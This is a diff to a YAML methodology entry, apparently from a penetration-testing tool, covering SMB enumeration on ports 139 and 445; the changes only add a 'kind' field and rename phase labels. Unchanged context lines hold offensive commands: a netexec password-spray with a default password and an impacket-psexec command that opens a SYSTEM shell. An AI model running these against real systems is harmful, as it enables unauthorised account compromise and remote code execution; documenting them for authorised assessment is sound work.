@@ -1,5 +1,6 @@
 id: smb
 title: SMB Enumeration & Assessment (Port 139 / 445)
+kind: service
 category: network
 description: Complete methodology for Server Message Block (SMB / Samba) on ports 139 and 445. Covers anonymous null sessions, share enumeration, RID cycling, password spraying, and PsExec.
 triggers:
@@ -14,7 +15,7 @@ tags:
 techniques:
   - id: smb-version-check
     title: SMB Version & Signing Fingerprint (NetExec)
-    phase: reconnaissance
+    phase: recon
     purpose: Identify the exact SMB protocol version, operating system release, build number, domain name, and whether SMB signing is required or enabled.
     commands:
       - cmd: netexec smb {{TARGET}}
@@ -92,7 +93,7 @@ techniques:
       - credential-hunting
   - id: smb-pass-spray
     title: SMB Password Spraying
-    phase: exploitation
+    phase: foothold
     purpose: Test a single password or default credential against all discovered user accounts.
     commands:
       - cmd: netexec smb {{TARGET}} -u users.txt -p '{{PASSWORD|Summer2024!}}' --continue-on-success
@@ -111,7 +112,7 @@ techniques:
       - noisy
   - id: smb-psexec-shell
     title: Remote Command Execution via PsExec
-    phase: exploitation
+    phase: foothold
     purpose: Spawn an interactive NT AUTHORITY\SYSTEM shell over SMB using administrative credentials.
     commands:
       - cmd: impacket-psexec '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}'
